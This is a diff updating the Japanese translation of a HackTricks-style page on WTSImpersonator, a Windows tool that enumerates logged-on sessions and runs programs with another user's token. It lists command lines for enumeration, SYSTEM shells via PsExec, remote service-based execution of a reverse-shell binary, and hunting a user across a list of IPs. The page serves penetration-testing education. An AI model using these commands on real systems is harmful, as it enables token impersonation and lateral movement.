@@ -1,55 +1,57 @@
-# WTS Impersonator
+# <span class="translation-source-anchor" id="wts-impersonator"></span>WTSのなりすまし
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**WTSImpersonator**はOmri Basoによるツールで、`\\pipe\LSM_API_service` RPC named pipeを通じて公開されているWindows Terminal Services APIsを使用し、ログオン中のセッションを列挙して、選択したユーザーのtokenでプロセスを起動します。ローカルでの列挙と実行に加え、リモートのサービスベースのワークフローにも対応しています。<sup>[[1]](#references)</sup>
+Omri Basoによる**WTSImpersonator**は、`\\pipe\LSM_API_service` RPC名前付きパイプを介して公開されるWindowsターミナルサービスAPIを使用し、ログオン中のセッションを列挙して、選択したユーザーのトークンでプロセスを起動します。ローカルでの列挙と実行に加え、リモートでのサービスベースのワークフローにも対応しています。<sup>[[1]](#references)</sup>
 
-## 基本機能
+## <span class="translation-source-anchor" id="core-functionality"></span>主な機能
 
-ローカルでの実行フローでは、次のAPIシーケンスを使用します。<sup>[[1]](#references)[[2]](#references)</sup>
+ローカル実行では、次のAPIシーケンスを使用します。<sup>[[1]](#references)[[2]](#references)</sup>
+
 ```text
 WTSEnumerateSessionsA → WTSQuerySessionInformationA → WTSQueryUserToken → CreateProcessAsUserW
 ```
-## Modules と usage
 
-- **ユーザーの列挙:** このツールは、ローカルまたはリモートホスト上のセッションを列挙できます。
+## <span class="translation-source-anchor" id="modules-and-usage"></span>モジュールと使い方
 
-- ローカル:
-```bash
-.\WTSImpersonator.exe -m enum
-```
-- リモートでは、IPアドレスまたはホスト名を指定します:
-```bash
-.\WTSImpersonator.exe -m enum -s 192.168.40.131
-```
+- **ユーザーの列挙:** ローカルホストまたはリモートホスト上のセッションを列挙できます。
 
-- **コマンドの実行:** `exec` および `exec-remote` モジュールには、service context が必要です。Microsoft のドキュメントでは、`WTSQueryUserToken` は呼び出し元が `LocalSystem` として `SE_TCB_NAME` privilege を持つ状態で実行される必要があると説明されています。<sup>[[2]](#references)</sup>
+  - Locally:
+    ```bash
+    .\WTSImpersonator.exe -m enum
+    ```
+  - リモートの場合は、IPアドレスまたはホスト名を指定します。
+    ```bash
+    .\WTSImpersonator.exe -m enum -s 192.168.40.131
+    ```
 
-- ローカルでのコマンド実行:
-```bash
-.\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
-```
-- PsExec を使用すると、テスト用に `LocalSystem` の command prompt を起動できます:
-```bash
-.\PsExec64.exe -accepteula -s cmd.exe
-```
+- **コマンドの実行:** `exec`モジュールと`exec-remote`モジュールには、サービスコンテキストが必要です。Microsoftの説明によると、`WTSQueryUserToken`を呼び出すには、呼び出し元が`LocalSystem`として`SE_TCB_NAME`特権を持って実行されている必要があります。<sup>[[2]](#references)</sup>
 
-- **リモートでのコマンド実行:** remote mode は PsExec に似た workflow で target 上に service を作成するため、その service を install および start する権限が必要です。<sup>[[1]](#references)</sup>
+  - ローカルでのコマンド実行:
+    ```bash
+    .\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
+    ```
+  - テストでは、PsExecを使用して`LocalSystem`のコマンドプロンプトを起動できます。
+    ```bash
+    .\PsExec64.exe -accepteula -s cmd.exe
+    ```
 
-- 例:
-```bash
-.\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
-```
+- **リモートでのコマンド実行:** リモートモードでは、PsExecに似たワークフローでターゲット上にサービスを作成するため、そのサービスをインストールして起動する権限が必要です。<sup>[[1]](#references)</sup>
 
-- **ユーザーの探索:** `user-hunter` モジュールは、host list を検索して指定されたユーザーの session を見つけ、その context で指定された program の実行を試みます。<sup>[[1]](#references)</sup>
-- 使用例:
-```bash
-.\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
-```
+  - Example:
+    ```bash
+    .\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
+    ```
+
+- **ユーザーの検索:** `user-hunter`モジュールは、ホストのリストから指定したユーザーのセッションを検索し、そのコンテキストで指定されたプログラムの実行を試みます。<sup>[[1]](#references)</sup>
+  - 使用例:
+    ```bash
+    .\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
+    ```
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
 - [1] [OmriBaso/WTSImpersonator](https://github.com/OmriBaso/WTSImpersonator)
-- [2] [Microsoft: `WTSQueryUserToken` 関数](https://learn.microsoft.com/en-us/windows/win32/api/wtsapi32/nf-wtsapi32-wtsqueryusertoken)
+- [2] [Microsoft: `WTSQueryUserToken`関数](https://learn.microsoft.com/en-us/windows/win32/api/wtsapi32/nf-wtsapi32-wtsqueryusertoken)
 
 {{#include ../../banners/hacktricks-training.md}}
